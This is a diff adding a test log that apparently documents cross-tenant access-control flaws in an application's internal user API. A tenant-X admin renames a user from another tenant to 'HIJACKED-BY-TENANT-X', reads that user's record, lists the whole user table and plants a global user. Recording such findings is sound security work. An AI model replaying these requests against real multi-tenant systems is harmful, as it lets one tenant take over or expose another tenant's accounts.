@@ -1,0 +1,19 @@
+tenant X=096d7c2a-8968-43ed-9a17-7bb0fd148abd  attacker=f10950f7-fea5-4316-a16e-76cc26851063  victim=43c0fdf8-d729-4275-9af6-0fa044e18a61 (only in tenant Y=8f581339-ab42-4145-9a7e-a747f487b54f)
+
+--- C1: PUT /internal/users/{id} (USER_WRITE, @TenantScoped at class) on the VICTIM app_user ---
+  before: name=Victim Admin | username=(null)
+  COMPANY_ADMIN(X) PUT /internal/users/{victim}                            -> HTTP 200 {"createdAt":"2026-10-01T12:23:23.651843","email":"victim-1790868203@example.invalid","globalStatus":"ACTIVE","id":"43c0
+  after : name=HIJACKED-BY-TENANT-X | username=(null)
+
+--- C2: GET /internal/users/{id} (USER_READ) -- cross-tenant READ of a global app_user ---
+  COMPANY_ADMIN(X) GET /internal/users/{victim}                            -> HTTP 200 {"createdAt":"2026-10-01T12:23:23.651843","email":"victim-1790868203@example.invalid","globalStatus":"ACTIVE","id":"43c0
+  COMPANY_ADMIN(X) GET /internal/users/filter (whole table?)               -> HTTP 200 {"content":[{"createdAt":"2026-10-01T12:22:43.690217","email":"admin@atlas.local","globalStatus":"ACTIVE","id":"f76eefb9
+  app_user rows visible in the DB: 9
+  tenants in the DB: 6
+
+--- C3: POST /internal/users (USER_WRITE) creating a global app_user ---
+  COMPANY_ADMIN(X) POST /internal/users                                    -> HTTP 409 {"message":"User already exists: email=planted-by-x@example.invalid companyId=null","status":409}
+  planted row: planted-by-x@example.invalid | global_status=ACTIVE
+
+--- C4: CompanyUserServiceImpl writes the GLOBAL status on invite/accept/createDirectMember ---
+  victim global_status now: ACTIVE
